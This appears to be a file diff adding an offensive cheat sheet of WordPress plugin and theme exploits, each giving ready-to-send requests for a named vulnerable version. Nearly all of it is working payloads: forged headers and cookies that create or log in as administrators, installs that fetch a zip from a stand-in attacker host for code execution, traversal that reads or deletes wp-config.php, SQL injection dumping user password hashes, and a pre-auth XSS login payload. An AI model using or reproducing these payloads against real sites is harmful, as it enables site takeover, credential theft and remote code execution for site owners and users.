@@ -1,0 +1,49 @@
+# Recurring WordPress plugin/theme vuln PATTERNS with real PoCs. Source: HackTricks / Patchstack.
+# Fingerprint the plugin+version first; hit UNAUTH paths first with clean payloads.
+
+## Trusted-header REST impersonation -> create admin (WooCommerce Payments <= 5.6.1)
+POST /wp-json/wp/v2/users        Header: X-Wcpay-Platform-Checkout-User: 1
+{"username":"pwn","email":"a@b.c","password":"x","roles":["administrator"]}      # expect 201
+
+## Cookie-trusted user switching -> login as UID 1 (Service Finder Bookings <= 6.1)
+GET /?switch_back=1              Cookie: original_user_id=1                        # -> Set-Cookie wordpress_logged_in_*
+
+## Social-login AJAX fallback -> account takeover (Jobmonster <= 4.7.9)
+POST /wp-admin/admin-ajax.php
+action=<social_login_action>&using=bogus&id=admin%40example.com                  # -> auth cookie for that email
+
+## REST key minting on username -> admin (OttoKit/SureTriggers <= 1.0.82)
+POST /wp-json/sure-triggers/v1/connection/create-wp-connection  {"username":"admin"}   # -> {"key":...}
+POST /wp-json/sure-triggers/v1/users  Header: X-Connection-Key: <key>  {"role":"administrator",...}
+
+## Nonce-gate misuse -> unauth plugin install -> RCE (FunnelKit <= 3.5.3)
+POST /wp-json/<fk-ns>/plugin/install_and_activate  {"_nonce":"<weak>","source":"https://attacker/mal.zip"}
+
+## Subscriber+ AJAX installer -> RCE (Motors theme <= 5.6.81)  (nonce leaked in the admin page HTML)
+POST /wp-admin/admin-ajax.php
+action=mvl_theme_install_base&nonce=<leaked>&plugin=https%3A%2F%2Fattacker%2Fmotors-...zip
+
+## Unauth arbitrary file DELETE via wp_ajax_nopriv + traversal (Litho theme < 3.1)
+curl -X POST https://t/wp-admin/admin-ajax.php \
+  -d 'action=litho_remove_font_family_action_data' -d 'fontfamily=../../../wp-config.php'
+
+## Unauth SQLi via s param (Depicter Slider <= 3.6.1)
+curl -G https://t/wp-admin/admin-ajax.php --data-urlencode 'action=depicter_search' \
+  --data-urlencode "s=' UNION SELECT user_login,user_pass FROM wp_users-- -"
+
+## Unauth SQLi + file download, nonce from public shortcode page (WP Job Portal <= 2.3.2)
+# nonce:  curl -s https://t/my-resumes/ | grep -oE 'name="_wpnonce" value="[a-f0-9]+' | cut -d'"' -f4
+POST /wp-admin/admin-post.php  task=savecategory&_wpnonce=<n>&parentid=0 OR 1=1-- -&cat_title=x&id=
+GET  /wp-admin/admin-post.php?task=downloadcustomfile&_wpnonce=<n>&upload_for=resume&entity_id=1&file_name=../../../wp-config.php
+
+## Unauth LFI via unvalidated template path (Kubio AI Page Builder <= 2.5.1)
+curl -i 'https://t/?__kubio-site-edit-iframe-classic-template=../../../../wp-config.php'
+
+## Stale-role restoration -> privesc (ASE <= 7.6.2.1) — while logged in as a downgraded user
+curl -s -b 'wordpress_logged_in=...' 'https://t/wp-admin/?reset-for=<your_username>'
+
+## XSS2Shell pre-auth login parser-differential XSS (core <= Aug-2026 backport; fixed 7.0.3)
+# whitespace after each '<' is significant:
+# <form method=post action=/wp-login.php>
+#  <input name=log value='< area id=ajaxurl href="/?rest_route=/&_method=GET&_jsonp=alert&_envelope=1">< div id=color-picker class=reset-pass-submit>< button class="wp-generate-pw color-option">X'>
+#  <input name=pwd value=x></form>
